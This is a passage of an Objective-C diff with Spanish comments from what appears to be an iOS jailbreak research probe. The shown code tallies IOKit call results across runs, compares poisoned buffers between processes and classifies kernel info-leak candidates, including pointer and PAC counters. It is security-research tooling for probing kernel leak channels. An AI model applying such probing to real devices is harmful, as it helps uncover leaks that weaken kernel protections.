+                    NSDictionary *w93_d = (NSDictionary *)w93_obj;
+                    int w93_pschema = w93_num(w93_d, @"schema", -1);
+                    NSString *w93_pfp = w93_str(w93_d, @"grid_fingerprint", @"");
+                    NSString *w93_nowfp = (q93_grid_fingerprint != nil) ? q93_grid_fingerprint : @"";
+                    // INTEGRACION: una huella VACIA en cualquiera de los dos lados tambien pone
+                    // el fichero en cuarentena. Si q93_grid_fingerprint fuese nil, ambos lados
+                    // degeneran a @"" a la vez, isEqualToString: dice que si, y la cuarentena --
+                    // que es la unica defensa contra comparar dos experimentos distintos -- pasa
+                    // POR CONSTRUCCION en vez de por coincidencia. Lo mismo con el centinela que
+                    // la Region 1 escribe si UTF8String devuelve NULL.
+                    if (w93_pschema != 1 ||
+                        [w93_pfp length] == 0 || [w93_nowfp length] == 0 ||
+                        [w93_nowfp isEqualToString:@"0000000000000000"] ||
+                        ![w93_pfp isEqualToString:w93_nowfp]) {
+                        // CUARENTENA TOTAL: no se lee ni una celda. Una rejilla distinta significa
+                        // otras formas, otros selectores u otro numero de repeticiones, y por tanto
+                        // otras claves canonicas: el join seria entre dos experimentos diferentes y
+                        // cualquier DIFFERS que saliera de ahi seria un artefacto del cambio de
+                        // rejilla, no una fuga.
+                        w93_prev_state = @"FAIL_WRONG_RUN";
+                        w93_prev = nil;
+                    } else {
+                        w93_prev      = w93_d;
+                        w93_prev_pid  = w93_num(w93_d, @"pid", -1);
+                        w93_prev_boot = w93_num64(w93_d, @"boottime_sec", -1LL);
+                        id w93_pc = w93_d[@"cells"];
+                        NSArray *w93_pcells = [w93_pc isKindOfClass:[NSArray class]] ? (NSArray *)w93_pc : nil;
+                        if (w93_pcells == nil || [w93_pcells count] == 0) {
+                            w93_prev_state = @"NOT_EVALUATED";
+                        } else {
+                            w93_prev_state = @"PASS";
+                        }
+                    }
+                }
+            }
+        }
+
+        // ---- P2: clasificacion de proceso.
+        // Dos pulsaciones de la tarjeta sin matar la app NO son una comparacion entre procesos:
+        // el mismo proceso, el mismo espacio de direcciones y el mismo estado de los drivers. Eso
+        // es NO EVALUADO, no "cero fugas". Esta es la rama que se toma cuando el usuario pulsa
+        // Bytes93 dos veces seguidas, que es como se va a usar la sonda la mayoria de las veces.
+        if (w93_prev != nil) {
+            w93_same_pid  = (w93_prev_pid  == (int)getpid())      ? 1 : 0;
+            w93_same_boot = (w93_prev_boot == q93_boottime_sec)   ? 1 : 0;
+        }
+
+        // ---- P3: las celdas de firma de ESTA corrida ------------------------------------------
+        // Se construyen ANTES del join porque son tambien el lado "ahora" de ese join, y se
+        // escriben en la Region 6, donde ya existen las dos anclas que el fichero tiene que
+        // llevar.
+        // ORDEN DELIBERADO: primero los tres controles negativos de V1, despues las celdas con
+        // bytes movidos. Si se hiciera al reves y una corrida produjera mas de Q93_SIG_MAX_CELLS
+        // celdas con diferencias, el tope expulsaria precisamente las tres filas de referencia que
+        // existen para que el fichero nunca quede vacio y la proxima corrida siempre tenga contra
+        // que comparar.
+        NSMutableArray *w93_sig_cell_array = [NSMutableArray array];
+        NSMutableSet   *w93_sig_seen = [NSMutableSet set];
+        for (int w93_pass = 0; w93_pass < 2; w93_pass++) {
+            for (id w93_r in q93_ledger) {
+                if ([w93_sig_cell_array count] >= (NSUInteger)Q93_SIG_MAX_CELLS) { break; }
+                if (![w93_r isKindOfClass:[NSDictionary class]]) { continue; }
+                NSDictionary *w93_rec = (NSDictionary *)w93_r;
+                if (!w93_is_call(w93_rec)) { continue; }
+                BOOL w93_isV1 = [w93_str(w93_rec, @"stage", @"") isEqualToString:@"V1"];
+                int  w93_dsum = w93_num(w93_rec, @"diffB", 0) + w93_num(w93_rec, @"diffS", 0);
+                if (w93_pass == 0 && w93_isV1) { w93_v1_called++; }
+                if (w93_pass == 0 && !w93_isV1) { continue; }
+                if (w93_pass == 1 && (w93_isV1 || w93_dsum <= 0)) { continue; }
+                NSString *w93_k = w93_str(w93_rec, @"key", @"");
+                if ([w93_k length] == 0 || [w93_sig_seen containsObject:w93_k]) { continue; }
+                [w93_sig_seen addObject:w93_k];
+                // Se copian SOLO los seis campos del contrato, nunca el registro entero. El campo
+                // ent es un double y si algun autor se saltara la guarda de [0.0,8.0] un NaN haria
+                // que +dataWithJSONObject: LANZARA al escribir el fichero. Copiando campo a campo
+                // el fichero de firmas es JSON-representable por construccion.
+                [w93_sig_cell_array addObject:@{
+                    @"key":   w93_k,
+                    @"kr":    w93_str(w93_rec, @"kr", @""),
+                    @"hash":  w93_str(w93_rec, @"hash", @""),
+                    @"diffB": @(w93_num(w93_rec, @"diffB", 0)),
+                    @"diffS": @(w93_num(w93_rec, @"diffS", 0)),
+                    @"hex":   w93_str(w93_rec, @"hex", @"")
+                }];
+            }
+        }
+        w93_sig_cells = (int)[w93_sig_cell_array count];
+
+        // ---- P4: join por clave canonica, solo si la comparacion es legitima.
+        if ([w93_prev_state isEqualToString:@"ABSENT"]) {
+            w93_state = @"NO_PREV_NOT_EVALUATED";
+        } else if ([w93_prev_state isEqualToString:@"PRESENT_UNPARSEABLE"]) {
+            w93_state = @"PREV_UNREADABLE_NOT_EVALUATED";
+        } else if ([w93_prev_state isEqualToString:@"FAIL_WRONG_RUN"]) {
+            w93_state = @"PREV_QUARANTINED_NOT_EVALUATED";
+        } else if ([w93_prev_state isEqualToString:@"NOT_EVALUATED"]) {
+            w93_state = @"PREV_EMPTY_NOT_EVALUATED";
+        } else if (w93_prev_pid < 0) {
+            // INTEGRACION: sin pid en el fichero previo no se sabe de que proceso salio. El
+            // defecto -1 hacia same_pid = 0 y de ahi CROSS_PROCESS_EVALUATED: una comparacion
+            // entre procesos declarada sobre un fichero de procedencia desconocida.
+            w93_state = @"PREV_NO_PID_NOT_EVALUATED";
+        } else if (w93_same_pid == 1) {
+            w93_state = @"SAME_PID_NOT_EVALUATED";
+        } else {
+            w93_state = @"CROSS_PROCESS_EVALUATED";
+        }
+
+        if ([w93_state isEqualToString:@"CROSS_PROCESS_EVALUATED"]) {
+            @autoreleasepool {
+                // Indice de la corrida previa por clave canonica. La clave lleva selector, forma,
+                // veneno y ordinal de repeticion (seccion 5.1), asi que es unica y DETERMINISTA
+                // entre corridas: dos procesos que corren el mismo calendario producen las mismas
+                // claves en el mismo orden y el join es exacto, no aproximado.
+                NSMutableDictionary *w93_prev_idx = [NSMutableDictionary dictionary];
+                id w93_pc2 = w93_prev[@"cells"];
+                NSArray *w93_pcells = [w93_pc2 isKindOfClass:[NSArray class]] ? (NSArray *)w93_pc2 : @[];
+                for (id w93_e in w93_pcells) {
+                    if (![w93_e isKindOfClass:[NSDictionary class]]) { continue; }
+                    NSString *w93_k = w93_str((NSDictionary *)w93_e, @"key", @"");
+                    if ([w93_k length] == 0) { continue; }
+                    w93_prev_idx[w93_k] = w93_e;
+                }
+
+                // Indice de ESTA corrida construido sobre w93_sig_cell_array, es decir sobre
+                // EXACTAMENTE el mismo conjunto que se escribio en el fichero de la corrida
+                // anterior: controles de V1 mas celdas con bytes movidos, mismo orden, mismo tope.
+                // Comparar el libro mayor ENTERO contra un fichero previo ya filtrado seria
+                // comparar dos conjuntos distintos: en la corrida probable de este aparato daria
+                // unas 2110 celdas ONLY_NOW cuando las dos corridas hicieron exactamente lo mismo,
+                // y ese numero entraria en el corpus como si fuera divergencia. Con los dos lados
+                // bajo la misma regla de inclusion, ONLY_NOW significa lo que dice: esta corrida
+                // produjo una celda digna de firma que la anterior no produjo.
+                NSMutableDictionary *w93_now_idx = [NSMutableDictionary dictionary];
+                for (id w93_r in w93_sig_cell_array) {
+                    if (![w93_r isKindOfClass:[NSDictionary class]]) { continue; }
+                    NSDictionary *w93_rec = (NSDictionary *)w93_r;
+                    NSString *w93_k = w93_str(w93_rec, @"key", @"");
+                    if ([w93_k length] == 0) { continue; }
+                    w93_now_idx[w93_k] = w93_rec;
+                }
+
+                for (NSString *w93_k in [w93_now_idx allKeys]) {
+                    NSDictionary *w93_now = (NSDictionary *)w93_now_idx[w93_k];
+                    NSDictionary *w93_old = (NSDictionary *)w93_prev_idx[w93_k];
+                    if (w93_old == nil) { w93_only_now++; continue; }
+                    NSString *w93_hn = w93_str(w93_now, @"hash", @"");
+                    NSString *w93_ho = w93_str(w93_old, @"hash", @"");
+                    // Sin hash en alguno de los dos lados la celda NO ES COMPARABLE, y no
+                    // comparable no es "distinta": contarla como DIFFERS inflaria
+                    // vecQ4_cells_differ, que es la cifra que acaba en la clave anomalies de la
+                    // cabecera de la interfaz. Un registro sin hash viola el contrato de 22 claves
+                    // de la seccion 5.2; que eso cueste la celda y no fabrique una anomalia.
+                    // w93_joined se incrementa DESPUES de esta guarda, de modo que se cumple
+                    // siempre joined == identical + differ, que es un invariante comprobable a
+                    // simple vista en el JSON.
+                    if ([w93_hn length] == 0 || [w93_ho length] == 0) { w93_uncomparable++; continue; }
+                    w93_joined++;
+                    if ((w93_num(w93_now, @"diffB", 0) + w93_num(w93_now, @"diffS", 0)) > 0 &&
+                        (w93_num(w93_old, @"diffB", 0) + w93_num(w93_old, @"diffS", 0)) > 0) {
+                        w93_comparable_both++;
+                    }
+                    if ([w93_hn isEqualToString:w93_ho]) {
+                        w93_identical++;
+                        continue;
+                    }
+                    w93_differ++;
+                    // CANDIDATO A FUGA solo si el kernel escribio bytes en LAS DOS corridas. Una
+                    // celda que una vez devolvio el veneno intacto y otra vez no es una diferencia
+                    // de COMPORTAMIENTO (el canal se abrio en una corrida y en la otra no), no una
+                    // diferencia de CONTENIDO entre dos lecturas del mismo canal. Se cuenta como
+                    // DIFFERS, que es cierto, y no como fuga, que no esta establecido.
+                    int w93_dn = w93_num(w93_now, @"diffB", 0) + w93_num(w93_now, @"diffS", 0);
+                    int w93_do = w93_num(w93_old, @"diffB", 0) + w93_num(w93_old, @"diffS", 0);
+                    if (w93_dn > 0 && w93_do > 0) {
+                        w93_leak_candidates++;
+                        if ([w93_leak_detail count] < 32) {
+                            [w93_leak_detail addObject:@{
+                                @"key":        w93_k,
+                                @"hash_now":   w93_hn,
+                                @"hash_prev":  w93_ho,
+                                @"hex_now":    w93_str(w93_now, @"hex", @""),
+                                @"hex_prev":   w93_str(w93_old, @"hex", @""),
+                                @"diffB_now":  @(w93_num(w93_now, @"diffB", 0)),
+                                @"diffB_prev": @(w93_num(w93_old, @"diffB", 0)),
+                                // INTEGRACION: el arranque entra en cada entrada. Dos procesos
+                                // del mismo arranque y dos de arranques distintos no significan
+                                // lo mismo -- en el segundo caso cambio todo el estado del
+                                // kernel -- y w93_same_boot se calculaba, se publicaba y no
+                                // decidia nada. Aqui queda pegado al candidato que califica.
+                                @"same_boot":  @(w93_same_boot)
+                            }];
+                        }
+                    }
+                }
+                for (NSString *w93_k in [w93_prev_idx allKeys]) {
+                    if (w93_now_idx[w93_k] == nil) { w93_only_prev++; }
+                }
+            }
+            w93_verdict = (w93_leak_candidates > 0)
+                ? @"V4_LEAK_CANDIDATES"
+                : ((w93_differ > 0) ? @"V4_CROSS_DIFFERS_NO_WRITTEN_BYTES" : @"V4_CROSS_IDENTICAL");
+        } else {
+            w93_verdict = [NSString stringWithFormat:@"V4_NOT_EVALUATED_%@", w93_state];
+        }
+
+
+        results[@"vecQ4_prev_state"]        = w93_prev_state;
+        results[@"vecQ4_prev_pid"]          = @(w93_prev_pid);
+        results[@"vecQ4_prev_boottime_sec"] = @(w93_prev_boot);
+        results[@"vecQ4_same_pid"]          = @(w93_same_pid);
+        results[@"vecQ4_same_boot"]         = @(w93_same_boot);
+        results[@"vecQ4_cells_joined"]      = @(w93_joined);
+        results[@"vecQ4_cells_identical"]   = @(w93_identical);
+        results[@"vecQ4_cells_differ"]      = @(w93_differ);
+        results[@"vecQ4_cells_only_now"]    = @(w93_only_now);
+        results[@"vecQ4_cells_only_prev"]   = @(w93_only_prev);
+        results[@"vecQ4_leak_candidates"]   = @(w93_leak_candidates);
+        results[@"vecQ4_v1_rows_called"]    = @(w93_v1_called);
+        results[@"vecQ4_cells_uncomparable"] = @(w93_uncomparable);
+        results[@"vecQ4_cells_comparable_both"] = @(w93_comparable_both);
+        results[@"vecQ4_join_scope"] = @"Los dos lados del join se construyen con la MISMA regla de "
+            "inclusion (las filas de V1 mas las celdas con bytes movidos, mismo tope), de modo que "
+            "solo_ahora significa que esta corrida produjo una celda digna de firma que la anterior "
+            "no produjo. LIMITE: la huella de rejilla resume CONSTANTES, no el calendario que de "
+            "verdad se ejecuto. Dos corridas con la misma rejilla pueden tomar ramas distintas (la "
+            "fuente de V3, o que el scaler abra en una y no en otra) y producir claves distintas sin "
+            "que ningun byte del kernel haya cambiado: por eso solo_ahora y solo_antes se publican "
+            "como contexto y NO cuentan como candidatos a fuga, que exigen bytes del kernel en las "
+            "dos corridas. vecQ4_cells_identical incluye celdas de capacidad cero, cuyo hash FNV-1a "
+            "coincide por construccion al no haber ni un byte que resumir.";
+        results[@"vecQ4_leak_detail"]       = w93_leak_detail;
+        results[@"vecQ4_state"]             = w93_state;
+        results[@"vecQ4_verdict"]           = w93_verdict;
+
+        log([NSString stringWithFormat:@"JB93-V4: estado=%@ prev=%@ same_pid=%d same_boot=%d",
+             w93_state, w93_prev_state, w93_same_pid, w93_same_boot]);
+        log([NSString stringWithFormat:@"JB93-V4: join=%d identicas=%d difieren=%d solo_ahora=%d solo_antes=%d candidatos=%d",
+             w93_joined, w93_identical, w93_differ, w93_only_now, w93_only_prev, w93_leak_candidates]);
+        isr_append_log(@"JB93-bytes.log",
+                       [NSString stringWithFormat:@"V4 %@ prev=%@ join=%d ident=%d differ=%d only_now=%d only_prev=%d leak=%d",
+                        w93_state, w93_prev_state, w93_joined, w93_identical, w93_differ,
+                        w93_only_now, w93_only_prev, w93_leak_candidates]);
+
+        // ===================================================================================
+        // ===== JB93 REGION 6: PIE, COMPUERTA Y VEREDICTO      (AUTOR 4) =====
+        // ===================================================================================
+        //
+        // CONTROL DE FLUJO: aqui no hay ni un solo return, ni un goto, ni una segunda llamada a
+        // done(). Todo fallo de cualquier region llego hasta este punto cayendo por los
+        // condicionales con su bandera puesta, nunca saliendo del bloque. Una segunda llamada a
+        // done() pondria running=false en ResearchView.swift:1121-1136 y RETIRARIA el boton
+        // Detener del toolbar (:618-631 solo lo pinta if running), dejando al usuario sin forma de
+        // parar una sonda que sigue llamando a IOConnectCallMethod. Por eso done(results) es la
+        // ultima sentencia del bloque y aparece exactamente una vez en toda la funcion.
+
+        // ---- Las sumas del pie se derivan del LIBRO MAYOR, no de acumuladores ------------------
+        // Leccion de JB92: la cifra que entra en la compuerta se deriva del registro de hechos, no
+        // de un contador que cualquiera de los cuatro autores puede tocar. Ninguna de estas tres
+        // sumas puede subir porque JB93 escriba un byte: todas salen de campos que q93_run_cell
+        // calculo comparando contra el veneno que el propio q93_run_cell acababa de pintar.
+        long f93_total_diff_bytes = 0L;
+        int  f93_accepted_cells   = 0;
+        int  f93_band_hits        = 0;
+        long f93_cand_a15         = 0L;
+        long f93_cand_pac         = 0L;
+        long f93_ledger_calls     = 0L;   // llamadas REALES contadas en el libro mayor
+        int  f93_ledger_cells     = 0;
+        int  f93_canary_cells     = 0;
+        // INTEGRACION, tres contadores nuevos y lo que decide cada uno:
+        //  f93_accepted_capacity  celdas aceptadas que ADEMAS pidieron sitio donde cupiera un
+        //                         byte. Es la que abre la rama de cero bytes; f93_accepted_cells
+        //                         sigue siendo el oraculo de aridad y se publica tal cual.
+        //  f93_malformed_cells    registros cuyo kr_raw no es un NSNumber. Arnes roto.
+        //  f93_retB_over_cap      celdas donde el kernel DECLARO haber escrito mas de la
+        //                         capacidad que se le dio. retB/retS se recogian y no los leia
+        //                         nadie; esto es la unica cifra que sale de ellos, y no recorta
+        //                         el examen de nada: la region examinada sigue siendo la
+        //                         capacidad declarada.
+        int  f93_accepted_capacity = 0;
+        int  f93_malformed_cells   = 0;
+        int  f93_retB_over_cap     = 0;
+
+        for (id f93_r in q93_ledger) {
+            if (![f93_r isKindOfClass:[NSDictionary class]]) { continue; }
+            NSDictionary *f93_rec = (NSDictionary *)f93_r;
+            f93_ledger_cells++;
+            if (!w93_is_call(f93_rec)) { continue; }
+            f93_ledger_calls++;
+            int f93_dB = w93_num(f93_rec, @"diffB", 0);
+            int f93_dS = w93_num(f93_rec, @"diffS", 0);
+            // diffS cuenta RANURAS de 8 bytes; se convierte a bytes para que las tres cifras del
+            // pie esten en la misma unidad y "bytes operativos" signifique bytes.
+            f93_total_diff_bytes += (long)f93_dB + (long)f93_dS * 8L;
+            f93_band_hits += w93_num(f93_rec, @"band1", 0) + w93_num(f93_rec, @"band2", 0);
+            f93_cand_a15  += (long)w93_num(f93_rec, @"cand5", 0);
+            f93_cand_pac  += (long)w93_num(f93_rec, @"candPAC", 0);
+            if (w93_num(f93_rec, @"canary", 0) != 0) { f93_canary_cells++; }
+            // ADMISIBILIDAD: una celda cuenta como ACEPTADA solo si (a) hubo llamada de verdad,
+            // (b) el selector estaba EN RANGO -- las celdas de control fuera de rango usan
+            // 0xFFFFFF y quedan excluidas por construccion, nunca por una lista -- y (c) el
+            // kern_return_t no es kIOReturnBadArgument. Cualquier codigo distinto de 0xE00002C2
+            // demuestra que las CINCO comprobaciones previas al despacho pasaron
+            // (selector en rango mas los cuatro chequeos de aridad), que es exactamente lo que
+            // JB90-E nunca consiguio demostrar.
+            // kr_raw se compara a traves de (unsigned int) a proposito. kern_return_t es int, y
+            // segun como el Autor 1 lo meta en un NSNumber el mismo codigo puede llegar aqui como
+            // -536870206 (signo extendido) o como 3758097090 (sin signo). Los dos truncan a
+            // 0xE00002C2 en 32 bits sin signo, asi que la comparacion es correcta en ambos casos;
+            // comparar el long long contra 0xE00002C2 fallaria en uno de los dos.
+            long long f93_sel = w93_num64(f93_rec, @"sel", -1LL);
+            if (!w93_has_num(f93_rec, @"kr_raw") || !w93_has_num(f93_rec, @"sel")) {
+                f93_malformed_cells++;
+                continue;
+            }
+            long long f93_kr  = w93_num64(f93_rec, @"kr_raw", 0LL);
+            if (w93_num64(f93_rec, @"retB", -1LL) > (long long)w93_num(f93_rec, @"outB", 0) ||
+                w93_num64(f93_rec, @"retS", -1LL) > (long long)w93_num(f93_rec, @"outS", 0)) {
+                f93_retB_over_cap++;
+            }
+            if (f93_sel >= 0LL && f93_sel <= 255LL && (unsigned int)f93_kr != 0xE00002C2u) {
+                f93_accepted_cells++;
+                if (w93_num(f93_rec, @"outB", 0) > 0 || w93_num(f93_rec, @"outS", 0) > 0) {
+                    f93_accepted_capacity++;
+                }
+            }
+        }
+
+        // RECONCILIACION. El libro mayor y el contador de llamadas de q93_run_cell tienen que
+        // decir lo mismo: run_cell incrementa q93_calls_made en el sitio de llamada y anade el
+        // registro al final de la misma celda, asi que en toda ruta especificada el numero de
+        // registros no-abandonados es igual al numero de llamadas. Si no lo es, o bien alguien
+        // llamo a IOConnectCallMethod fuera de run_cell (prohibido por la seccion 5), o bien un
+        // registro de abandono lleva un kr_name que no empieza por SKIPPED ni por ABORT y mi
+        // filtro lo esta contando como llamada. En los dos casos f93_accepted_cells deja de ser
+        // de fiar, y f93_accepted_cells es LA cifra que abre la compuerta. Se trata como arnes
+        // roto: fallar hacia NO EVALUADO es correcto, fallar hacia "canal abierto" no lo es.
+        long f93_calls_made = (long)q93_calls_made;
+        int  f93_ledger_mismatch = (f93_ledger_calls != f93_calls_made) ? 1 : 0;
+
+        int  f93_detector_certified = (int)k93_detector_certified;
+        int  f93_published          = (int)k93_published;
+        // INTEGRACION: el control negativo llega como TRIESTADO desde la Region 2.
+        //   -1 los tres controles no llegaron a correr  -> NO EVALUADO, no arnes roto
+        //    0 un control movio bytes en su region declarada -> ARNES ROTO
+        //    1 los tres corrieron limpios
+        // Con el booleano anterior, una parada en el primer segundo dejaba neg_clean en 0 y el
+        // pie publicaba BYTES93_HARNESS_BROKEN, lo que ademas hacia INALCANZABLE la rama
+        // BYTES93_DETECTOR_UNKNOWN: su propia corrida de ejemplo caia en la rama de arriba.
+        int  f93_neg_state          = (int)k93_neg_state;
+
+        // ---- Separacion autotest / operativo, POR CONSTRUCCION, no por resta ------------------
+        // q93_ledger contiene UNICAMENTE registros de IOConnectCallMethod. Los 16 bytes del memcpy
+        // de V1.1 y los bytes del sysctl de V1.2 viven en contadores k93_* que jamas entran en el
+        // libro mayor. Por eso f93_total_diff_bytes ya es solo-IOKit y no hace falta restarle
+        // nada: con la resta, un error de signo reaparece cada vez; con libros separados, un byte
+        // de autotest que llegara al libro operativo seria un error de TIPO, visible.
+        long f93_selftest_bytes = f93_published
+            ? ((long)k93_selftest_detected + (long)k93_sysctl_bytes)
+            : -1L;
+
+        // DESVIACION DELIBERADA de la seccion 3.3, explicada entera porque es la unica que cambia
+        // un numero publicado. La especificacion define
+        //     f93_operative_bytes = k93_published ? f93_total_diff_bytes : -1L;
+        // que en la corrida MAS PROBABLE de este aparato (las 256 formas por 6 selectores
+        // devolviendo 0xE00002C2, f93_accepted_cells == 0) vale CERO. Pero la propia seccion 1.1
+        // documenta que la corrida mas probable produce BYTES93_..._K-1, y la escalera de 3.2
+        // clasifica esa misma corrida como CHANNEL_MUTE_NOT_EVALUATED. Publicar K0 ahi seria
+        // escribir en el corpus un cero de bytes operativos producido por un canal que nunca se
+        // abrio: exactamente el "cero infalsable" que JB93 existe para eliminar, reintroducido en
+        // el ultimo renglon del vector. Un cero de bytes solo significa algo cuando consta que el
+        // kernel LLEGO a despachar, y eso es justo lo que f93_accepted_cells > 0 certifica.
+        // f93_total_diff_bytes se publica aparte y sin condiciones, asi que el numero crudo no se
+        // pierde: un revisor ve la suma del libro mayor y, al lado, si esa suma era interpretable.
+        // INTEGRACION: la condicion pasa de f93_accepted_cells a f93_accepted_capacity. Una
+        // celda de capacidad (0,0) -- que es literalmente la forma del control negativo NC2 --
+        // puede pasar la aridad y no puede transportar ni un byte: su cero no es una medida.
+        long f93_operative_bytes = (f93_published && f93_accepted_capacity > 0)
+            ? f93_total_diff_bytes
+            : -1L;
+
+        // f93_cross_differ: -1 es NO EVALUADO y nunca cero. Mismo motivo: "ninguna celda difiere
+        // entre procesos" solo es una medida si hubo dos procesos distintos y un fichero previo
+        // con la misma rejilla del que leer.
+        // INTEGRACION: ademas de los dos procesos y la rejilla, hace falta que ALGUNA celda
+        // llevara bytes del kernel en LAS DOS corridas. En la corrida probable de este aparato
+        // las unicas filas firmadas son los tres controles negativos de V1, cuyo contenido es
+        // el veneno que pintamos nosotros: dos corridas comparan ahi 0xAA contra 0xAA, salen
+        // identicas por construccion y publicar X0 seria decir "cero fugas" sobre tres filas
+        // que no llevan ni un byte del kernel.
+        int f93_cross_differ = ([w93_state isEqualToString:@"CROSS_PROCESS_EVALUATED"] &&
+                                w93_comparable_both > 0)
+            ? w93_differ
+            : -1;
+        if ([w93_state isEqualToString:@"CROSS_PROCESS_EVALUATED"] && w93_comparable_both == 0) {
+            w93_state = @"NO_KERNEL_BYTES_NOT_EVALUATED";
+            w93_verdict = @"V4_NOT_EVALUATED_NO_KERNEL_BYTES";
+            results[@"vecQ4_state"]   = w93_state;
+            results[@"vecQ4_verdict"] = w93_verdict;
+        }
+
+        // ---- REGLA DE ADMISIBILIDAD: escalera de SEIS ramas, todas alcanzables ----------------
+        // Se evalua EN ESTE ORDEN. La rama DESCONOCIDO va antes que cualquier rama que afirme un
+        // cero, porque sin saber si el instrumento funcionaba un cero no es una medida.
+        //
+        // En que corrida concreta se toma cada rama -- ninguna es codigo muerto:
+        //
+        //  HARNESS_BROKEN              un autor reinicia q93_out_struct_cnt DESPUES de la llamada
+        //                              en vez de antes y NC2 (capacidad 0 en los dos canales)
+        //                              devuelve bytes movidos; o el canario de 256 bytes aparece
+        //                              pisado; o el libro mayor y q93_calls_made no cuadran.
+        //  DETECTOR_UNKNOWN            el usuario pulsa la tarjeta y pulsa Detener en el primer
+        //                              segundo: isr_stopped() corta antes de que V1 publique.
+        //  DETECTOR_FAILED             el sandbox de tercero deniega kern.ostype, sysctlbyname
+        //                              devuelve -1 y ni un byte se mueve en el control positivo.
+        //  CHANNEL_MUTE_NOT_EVALUATED  LA CORRIDA MAS PROBABLE EN ESTE APARATO. Las 256 formas por
+        //                              6 selectores devuelven 0xE00002C2 igual que los 256/256 de
+        //                              JB90-E. El veredicto es NO EVALUADO, NO "cero fugas".
+        //  CHANNEL_OPEN_ZERO_BYTES     el scaler responde KERN_SUCCESS con D=4096 y devuelve el
+        //                              veneno intacto: exito con cero bytes, establecido.
+        //  CHANNEL_OPEN_BYTES_SEEN     cualquier celda devuelve un byte distinto del veneno.
+        //
+        // La rama CHANNEL_OPEN_ZERO_BYTES no puede recibir nunca un -1: para llegar a ella hay que
+        // haber pasado k93_published != 0 (rama 2) y f93_accepted_cells != 0 (rama 4), que son las
+        // dos unicas condiciones bajo las que f93_operative_bytes vale -1.
+        // INTEGRACION: la escalera pasa de SEIS ramas a OCHO, y las dos nuevas no son adorno.
+        //
+        //  NEG_CONTROLS_NOT_RUN        f93_neg_state == -1. Corrida concreta: el sandbox niega
+        //                              IOSurfaceRoot, q93_conn_iosurf queda en 0 y los tres
+        //                              controles vuelven SKIPPED_NO_CONN con diff 0. Antes esos
+        //                              tres ceros se leian como "controles limpios" y la corrida
+        //                              certificaba un arnes que no habia ejecutado ni un control.
+        //  CHANNEL_OPEN_ZERO_CAPACITY  hubo aridad aceptada pero NINGUNA celda aceptada pidio
+        //                              capacidad. Corrida concreta: NC2 (selector 8, capacidad
+        //                              (0,0)) contesta kIOReturnNotPrivileged mientras todo lo
+        //                              demas contesta BadArgument. Antes eso abria la rama de
+        //                              cero bytes con admissible = 1: un cero medido sobre una
+        //                              region de cero bytes.
+        //
+        // Y el orden cambia para que DETECTOR_UNKNOWN deje de ser codigo muerto: su corrida de
+        // ejemplo (pulsar Detener en el primer segundo) caia antes en HARNESS_BROKEN.
+        NSString *f93_admissibility = nil;
+        int f93_admissible = 0;
+        if ((int)q93_canary_broken == 1 || f93_neg_state == 0 ||
+            f93_ledger_mismatch == 1 || f93_malformed_cells > 0) {
+            f93_admissibility = @"BYTES93_HARNESS_BROKEN";          f93_admissible = 0;
+        } else if (f93_published == 0) {
+            f93_admissibility = @"BYTES93_DETECTOR_UNKNOWN";        f93_admissible = 0;
+        } else if (f93_neg_state < 0) {
+            f93_admissibility = @"BYTES93_NEG_CONTROLS_NOT_RUN";    f93_admissible = 0;
+        } else if (f93_detector_certified == 0) {
+            f93_admissibility = @"BYTES93_DETECTOR_FAILED";         f93_admissible = 0;
+        } else if (f93_accepted_cells == 0) {
+            f93_admissibility = @"BYTES93_CHANNEL_MUTE_NOT_EVALUATED"; f93_admissible = 0;
+        } else if (f93_accepted_capacity == 0) {
+            f93_admissibility = @"BYTES93_CHANNEL_OPEN_ZERO_CAPACITY_NOT_EVALUATED"; f93_admissible = 0;
+        } else if (f93_operative_bytes == 0L) {
+            f93_admissibility = @"BYTES93_CHANNEL_OPEN_ZERO_BYTES"; f93_admissible = 1;
+        } else {
+            f93_admissibility = @"BYTES93_CHANNEL_OPEN_BYTES_SEEN"; f93_admissible = 1;
+        }
+
+        // ---- Cadena verdict del titular ------------------------------------------------------
+        // Cada especificador casa con el tipo DECLARADO del argumento, que en arm64 no es una
+        // formalidad: los variadicos van por la pila y un %d contra un long lee basura.
+        //   %d  -> int   f93_detector_certified, f93_neg_state, f93_accepted_cells,
+        //                f93_band_hits, f93_cross_differ
+        //   %ld -> long  f93_calls_made, f93_operative_bytes
+        NSString *f93_verdict = [NSString stringWithFormat:
+            @"BYTES93_D%d_N%d_A%d_C%ld_K%ld_P%d_X%d",
+            f93_detector_certified,
+            f93_neg_state,
+            f93_accepted_cells,
+            f93_calls_made,
+            f93_operative_bytes,
+            f93_band_hits,
+            f93_cross_differ];
+
+        // El arnes roto manda sobre todo lo demas: si NC1/NC2/NC3 ensuciaron el bufer, si el
+        // canario aparecio pisado o si el libro mayor no cuadra con el contador de llamadas,
+        // ningun numero de esta corrida vale nada y hay que decirlo donde se vea.
+        // INTEGRACION, dos cambios. El conjunto f93_admissible == 0 era una conjuncion muerta
+        // (la rama de arnes roto pone admissible a 0 siempre) y se quita. Y el veredicto se
+        // PREFIJA en vez de sustituirse: la cadena anterior lleva C, A, K y X, que son
+        // exactamente los numeros que hacen falta para entender POR QUE el arnes esta roto, y
+        // machacarla los borraba del corpus justo en la corrida en la que mas valen.
+        if ([f93_admissibility isEqualToString:@"BYTES93_HARNESS_BROKEN"]) {
+            f93_verdict = [NSString stringWithFormat:@"BYTES93_HARNESS_BROKEN_%@", f93_verdict];
+            log(@"JB93: *** ARNES ROTO *** ningun numero de esta corrida es interpretable.");
+            log([NSString stringWithFormat:@"JB93: canario=%d neg_state=%d malformadas=%d libro=%ld llamadas=%ld",
+                 (int)q93_canary_broken, f93_neg_state, f93_malformed_cells,
+                 f93_ledger_calls, f93_calls_made]);
+            isr_append_log(@"JB93-bytes.log",
+                           [NSString stringWithFormat:@"HARNESS_BROKEN canary=%d neg_state=%d malformed=%d ledger_calls=%ld calls_made=%ld canary_cells=%d",
+                            (int)q93_canary_broken, f93_neg_state, f93_malformed_cells,
+                            f93_ledger_calls, f93_calls_made, f93_canary_cells]);
+        }
+
+        // ---- Llenado del diccionario results -------------------------------------------------
+        results[@"vec93_total_diff_bytes"] = @(f93_total_diff_bytes);
+        results[@"vec93_selftest_bytes"]   = @(f93_selftest_bytes);
+        results[@"vec93_operative_bytes"]  = @(f93_operative_bytes);
+        results[@"vec93_band_hits"]        = @(f93_band_hits);
+        results[@"vec93_cand_a15"]         = @(f93_cand_a15);
+        results[@"vec93_cand_pac"]         = @(f93_cand_pac);
+        results[@"vec93_admissible"]       = @(f93_admissible);
+        results[@"vec93_admissibility"]    = f93_admissibility;
